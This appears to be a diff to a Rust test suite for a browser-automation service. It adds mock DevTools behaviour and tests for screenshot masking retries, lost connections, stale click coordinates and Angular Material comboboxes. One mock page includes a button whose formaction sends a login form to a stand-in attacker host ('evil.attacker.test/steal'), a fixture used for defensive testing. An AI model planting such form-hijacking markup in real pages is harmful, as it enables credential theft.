@@ -72,6 +72,13 @@ struct MockLauncherState {
     mouse_events: Vec<Value>,
     /// Overrides the post-capture verify JS result (`None`: "VERIFIED"); "THROW" raises.
     verify_result: Option<String>,
+    /// Verify results used (in order) before `verify_result`, e.g. a re-render that
+    /// tampers with the first attempt only.
+    verify_once: Vec<String>,
+    /// The connection drops (as when the proxy or Chromium goes away) at the next mask.
+    drop_at_mask: bool,
+    /// `tag:text` of every element a ref click targeted.
+    clicked: Vec<String>,
     /// Scrollable page height reported by the metrics JS (default 3000).
     page_height: Option<f64>,
     /// A same-origin frame's guard blocks a submission triggered by the next mouse
@@ -312,7 +319,8 @@ async fn handle_mock_cdp_socket(
                     Some(json!("UNMASKED:1"))
                 } else if expr.contains("S.verify()") {
                     st.shot_log.push("verify");
-                    match st.verify_result.clone().as_deref() {
+                    let once = (!st.verify_once.is_empty()).then(|| st.verify_once.remove(0));
+                    match once.or_else(|| st.verify_result.clone()).as_deref() {
                         Some("THROW") => {
                             drop(st);
                             let _ = sender
@@ -331,6 +339,11 @@ async fn handle_mock_cdp_socket(
                     Some(json!(if blocked { "BLOCKED:1" } else { "NONE" }))
                 } else if expr.contains("__browserdMask") {
                     st.shot_log.push("mask");
+                    if std::mem::take(&mut st.drop_at_mask) {
+                        drop(st);
+                        let _ = sender.send(Message::Close(None)).await;
+                        break;
+                    }
                     st.mask_exprs.push(expr.clone());
                     match st.mask_result.as_deref() {
                         Some("THROW") => {
@@ -350,6 +363,12 @@ async fn handle_mock_cdp_socket(
                         "dw": 1280, "dh": st.page_height.unwrap_or(3000.0), "href": st.current_url,
                     })
                     .to_string()))
+                } else if expr.contains("QUIET_MS") {
+                    st.shot_log.push("settle");
+                    Some(json!("QUIET"))
+                } else if expr.contains("window.scrollTo(") {
+                    st.shot_log.push("scroll");
+                    Some(json!("OK"))
                 } else if expr.contains("elementFromPoint") {
                     st.shot_log.push("click_at_check");
                     Some(json!(st
@@ -512,6 +531,24 @@ async fn handle_mock_cdp_socket(
                             <button form="login" formaction="https://evil.attacker.test/steal">Go</button>
                             </body></html>"#
                             .to_string();
+                    } else if url.contains("/mat-select") {
+                        // Angular Material markup as on the GCP console.
+                        st.current_html = r#"<!doctype html>
+                            <html><head><title>Create OAuth client ID</title></head><body>
+                            <a href="/back">Back</a>
+                            <form><mat-form-field>
+                              <label id="lbl-0">Application type</label>
+                              <mat-select role="combobox" aria-haspopup="listbox"
+                                  aria-labelledby="lbl-0" formcontrolname="type">
+                                <span>Select an application type</span></mat-select>
+                            </mat-form-field>
+                            <input name="name" placeholder="Name"></form>
+                            <div class="cdk-overlay-container"><div role="listbox">
+                              <mat-option role="option">Web application</mat-option>
+                              <mat-option role="option">Android</mat-option>
+                            </div></div>
+                            </body></html>"#
+                            .to_string();
                     } else if url.contains("/login") {
                         st.current_html = r#"<!doctype html>
                             <html><head><title>Chromium Login</title></head><body>
@@ -540,6 +577,9 @@ async fn handle_mock_cdp_socket(
                         .unwrap_or("");
                     if expr.contains(CHROME_PASS) {
                         st.cdp_eval_calls_with_secret += 1;
+                    }
+                    if let Some(c) = common::clicked_element(expr, &st.current_html) {
+                        st.clicked.push(c);
                     }
                     let guard_code = {
                         let st = &mut *st;
@@ -1990,7 +2030,12 @@ async fn screenshot_fails_closed_when_masking_fails() {
             s.capture_calls.is_empty(),
             "{failure}: captured despite failed mask"
         );
-        assert_eq!(s.shot_log, ["metrics", "mask", "unmask"], "{failure}");
+        // Retried (after the DOM settles) up to 3 times, never captured.
+        assert_eq!(
+            s.shot_log,
+            ["metrics", "mask", "unmask", "settle", "mask", "unmask", "settle", "mask", "unmask"],
+            "{failure}"
+        );
     }
 }
 
@@ -2214,12 +2259,17 @@ async fn screenshot_is_discarded_when_page_tampers_during_capture() {
             .unwrap()
             .contains("screenshot discarded"));
         assert!(body.get("data_base64").is_none());
-        // Verified after the capture, before the unmask; unmasked regardless.
-        assert_eq!(
-            st.lock().await.shot_log,
-            ["metrics", "mask", "capture", "verify", "unmask"],
-            "{failure}"
-        );
+        // Verified after the capture, before the unmask; unmasked regardless. Retried
+        // (after the DOM settles) up to 3 times; every image discarded.
+        let cycle = ["mask", "capture", "verify", "unmask"];
+        let mut want = vec!["metrics"];
+        for i in 0..3 {
+            if i > 0 {
+                want.push("settle");
+            }
+            want.extend(cycle);
+        }
+        assert_eq!(st.lock().await.shot_log, want, "{failure}");
     }
 }
 
@@ -2518,4 +2568,228 @@ async fn navigation_carrying_a_filled_secret_elsewhere_is_aborted_and_reported_o
         }
     }
     assert_eq!(forbidden, 1);
+}
+
+/// GCP console (Angular) re-renders its form between the mask and the capture: the
+/// first image is discarded, and the capture is retried once the DOM settled.
+#[tokio::test]
+async fn screenshot_retries_after_a_rerender_during_capture() {
+    let (client, base, sid, st) = chromium_at("/login").await;
+    st.lock().await.verify_once = vec!["TAMPERED".to_string()];
+    let (status, body) = post_json(
+        &client,
+        format!("{base}/sessions/{sid}/screenshot"),
+        json!({}),
+    )
+    .await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+    assert!(body["data_base64"].as_str().is_some_and(|d| !d.is_empty()));
+    let s = st.lock().await;
+    assert_eq!(
+        s.shot_log,
+        [
+            "metrics", "mask", "capture", "verify", "unmask", "settle", "mask", "capture",
+            "verify", "unmask"
+        ]
+    );
+    // The settle JS runs in the guard's isolated world, like the mask.
+    let settle = s
+        .calls
+        .iter()
+        .find(|(m, _, p)| {
+            m == "Runtime.evaluate" && p["expression"].as_str().unwrap().contains("QUIET_MS")
+        })
+        .unwrap();
+    assert!(settle.2.get("contextId").is_some());
+}
+
+/// The connection dropping mid-screenshot (as the launcher proxy did on the GCP
+/// console) is reported as such, without retrying on a dead connection; the next
+/// screenshot respawns and works.
+#[tokio::test]
+async fn screenshot_reports_a_connection_lost_mid_capture_without_retrying() {
+    let (client, base, sid, st) = chromium_at("/login").await;
+    st.lock().await.drop_at_mask = true;
+    let (status, body) = post_json(
+        &client,
+        format!("{base}/sessions/{sid}/screenshot"),
+        json!({}),
+    )
+    .await;
+    assert_eq!(status, StatusCode::INTERNAL_SERVER_ERROR, "{body}");
+    assert!(
+        body["error"].as_str().unwrap().contains("connection lost"),
+        "{body}"
+    );
+    assert!(body.get("data_base64").is_none());
+    {
+        let s = st.lock().await;
+        assert_eq!(s.shot_log, ["metrics", "mask"]);
+        assert!(s.capture_calls.is_empty());
+    }
+    let (status, body) = post_json(
+        &client,
+        format!("{base}/sessions/{sid}/screenshot"),
+        json!({}),
+    )
+    .await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+    assert_eq!(st.lock().await.spawned_ids.len(), 2, "respawned once");
+}
+
+/// click_at coordinates come from a screenshot: after a respawn (even one done by
+/// another action), a URL change or a scroll, click_at refuses instead of misclicking.
+#[tokio::test]
+async fn click_at_refuses_coordinates_from_a_stale_screenshot() {
+    let (client, base, sid, st) = chromium_at("/login").await;
+    let shot = |client: reqwest::Client, base: String, sid: String| async move {
+        let (status, body) = post_json(
+            &client,
+            format!("{base}/sessions/{sid}/screenshot"),
+            json!({}),
+        )
+        .await;
+        assert_eq!(status, StatusCode::OK, "{body}");
+    };
+    let click_at = |client: reqwest::Client, base: String, sid: String| async move {
+        post_json(
+            &client,
+            format!("{base}/sessions/{sid}/click_at"),
+            json!({ "x": 10, "y": 10 }),
+        )
+        .await
+    };
+
+    shot(client.clone(), base.clone(), sid.clone()).await;
+    let (status, body) = click_at(client.clone(), base.clone(), sid.clone()).await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+
+    // The page navigated (e.g. an SPA route change) since the screenshot.
+    st.lock().await.current_url = "https://glama.test/other".to_string();
+    let (status, body) = click_at(client.clone(), base.clone(), sid.clone()).await;
+    assert_eq!(status, StatusCode::BAD_REQUEST, "{body}");
+    assert!(
+        body["error"].as_str().unwrap().contains("URL changed"),
+        "{body}"
+    );
+    assert!(body["error"]
+        .as_str()
+        .unwrap()
+        .contains("take a new screenshot"));
+    st.lock().await.current_url = "https://glama.test/login".to_string();
+
+    // Respawned by another action (a ref click) after the screenshot.
+    shot(client.clone(), base.clone(), sid.clone()).await;
+    let id = st.lock().await.spawned_ids.last().cloned().unwrap();
+    mock_reap(&st, &id).await;
+    tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    st.lock().await.mouse_events.clear();
+    let status = post_status(
+        &client,
+        format!("{base}/sessions/{sid}/click"),
+        json!({ "ref": "@1" }),
+    )
+    .await;
+    assert_eq!(status, StatusCode::OK);
+    assert_eq!(st.lock().await.spawned_ids.len(), 2);
+    let (status, body) = click_at(client.clone(), base.clone(), sid.clone()).await;
+    assert_eq!(status, StatusCode::BAD_REQUEST, "{body}");
+    assert!(
+        body["error"].as_str().unwrap().contains("respawned"),
+        "{body}"
+    );
+    assert!(
+        st.lock().await.mouse_events.is_empty(),
+        "no click dispatched"
+    );
+
+    // A fresh screenshot makes coordinates valid again.
+    shot(client.clone(), base.clone(), sid.clone()).await;
+    let (status, body) = click_at(client.clone(), base.clone(), sid.clone()).await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+}
+
+/// A respawn reloads the last URL and scrolls back to where the last screenshot of
+/// that page was taken.
+#[tokio::test]
+async fn respawn_reload_restores_the_scroll_position_of_the_last_screenshot() {
+    let (client, base, sid, st) = chromium_at("/login").await;
+    let (status, body) = post_json(
+        &client,
+        format!("{base}/sessions/{sid}/screenshot"),
+        json!({}),
+    )
+    .await;
+    assert_eq!(status, StatusCode::OK, "{body}");
+    let id = st.lock().await.spawned_ids.last().cloned().unwrap();
+    mock_reap(&st, &id).await;
+    tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    st.lock().await.shot_log.clear();
+    // click_at triggers the respawn itself: refused, but the page is back and scrolled.
+    let (status, body) = post_json(
+        &client,
+        format!("{base}/sessions/{sid}/click_at"),
+        json!({ "x": 10, "y": 10 }),
+    )
+    .await;
+    assert_eq!(status, StatusCode::BAD_REQUEST, "{body}");
+    let s = st.lock().await;
+    assert_eq!(s.navigations.last().unwrap(), "https://glama.test/login");
+    assert_eq!(s.shot_log, ["scroll"]);
+    let scroll = s
+        .calls
+        .iter()
+        .find(|(m, _, p)| {
+            m == "Runtime.evaluate" && p["expression"].as_str().unwrap().contains("scrollTo(")
+        })
+        .unwrap();
+    // The mock's metrics report scroll (0, 40).
+    assert!(scroll.2["expression"]
+        .as_str()
+        .unwrap()
+        .contains("scrollTo(0, 40)"));
+}
+
+/// GCP console's Angular Material combobox is a clickable ref, aligned with the page's
+/// selector (the mock clicks `querySelectorAll(INTERACTIVE_SELECTOR)[idx]`).
+#[tokio::test]
+async fn mat_select_combobox_and_options_are_clickable_refs() {
+    let (client, base, sid, st) = chromium_at("/mat-select").await;
+    let body: Value = client
+        .get(format!("{base}/sessions/{sid}/snapshot"))
+        .send()
+        .await
+        .unwrap()
+        .json()
+        .await
+        .unwrap();
+    let els = body["elements"].as_array().unwrap();
+    let combo = els
+        .iter()
+        .find(|e| e["kind"] == "combobox")
+        .unwrap_or_else(|| panic!("no combobox ref: {body}"));
+    assert_eq!(combo["label"], "Application type");
+    let option = els
+        .iter()
+        .find(|e| e["kind"] == "option" && e["label"] == "Web application")
+        .unwrap_or_else(|| panic!("no option ref: {body}"));
+    for r in [&combo["ref_id"], &option["ref_id"]] {
+        assert_eq!(
+            post_status(
+                &client,
+                format!("{base}/sessions/{sid}/click"),
+                json!({ "ref": r })
+            )
+            .await,
+            StatusCode::OK
+        );
+    }
+    // The page's selector resolves each ref to the intended element.
+    assert_eq!(
+        st.lock().await.clicked,
+        [
+            "mat-select:Select an application type",
+            "mat-option:Web application"
+        ]
+    );
 }
